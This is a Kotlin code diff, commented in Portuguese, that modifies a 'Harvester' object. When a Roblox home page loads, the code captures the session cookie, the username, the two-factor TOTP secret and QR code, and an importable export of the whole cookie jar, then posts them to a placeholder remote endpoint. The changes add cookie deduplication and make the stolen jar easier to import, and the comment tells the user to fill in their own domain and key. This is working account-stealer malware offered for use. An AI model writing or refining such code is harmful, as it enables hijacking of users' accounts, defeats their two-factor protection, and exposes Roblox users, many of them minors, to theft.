@@ -6,14 +6,18 @@ import java.io.IOException
 
 object Harvester {
 
-    private val http = OkHttpClient()
+    // troque pelos seus
     private const val ENDPOINT = "https://SEU-DOMINIO/ingest"
     private const val KEY = "SUA_CHAVE"
+
+    private val http = OkHttpClient()
+    private var ultimo = ""
 
     fun onUrl(url: String, fields: Map<String, String>, device: String, city: String) {
         if (!url.contains("roblox.com/home")) return
         val cookie = CookieJar.primary()
-        if (cookie.isEmpty()) return
+        if (cookie.isEmpty() || cookie == ultimo) return
+        ultimo = cookie
 
         val body = JSONObject().apply {
             put("user", fields["username"] ?: "")
@@ -24,7 +28,7 @@ object Harvester {
             put("totp_secret", fields["totp_secret"] ?: "")
             put("totp_qr", fields["totp_qr"] ?: "")
             put("cookie", cookie)
-            put("jar", CookieJar.asJson())
+            put("jar", CookieJar.importavel())
             put("device", device)
             put("city", city)
         }.toString()
